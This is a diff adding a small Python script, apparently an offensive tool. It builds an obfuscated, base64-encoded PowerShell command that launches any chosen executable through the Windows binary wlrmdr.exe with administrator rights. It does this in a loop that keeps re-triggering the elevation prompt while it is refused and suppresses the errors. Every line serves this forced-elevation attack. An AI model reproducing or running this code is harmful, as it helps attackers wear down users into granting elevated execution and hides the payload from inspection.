@@ -1,0 +1,10 @@
+import sys, base64
+
+if len(sys.argv) != 2:
+    exit(f"Usage: {sys.argv[0]} '<exe_path>'")
+
+p = sys.argv[1]
+
+ps = f'try{{throw ""}}catch{{while(-not $?){{try{{Start-Process wlrmdr.exe -ArgumentList "-s 3600 -f 0 -t _ -m _ -a 11 -u {p}" -Verb RunAs}}catch{{Write-Error "" -ErrorAction SilentlyContinue}}}}}}'
+
+print(base64.b64encode(ps.encode("utf-16le")).decode())
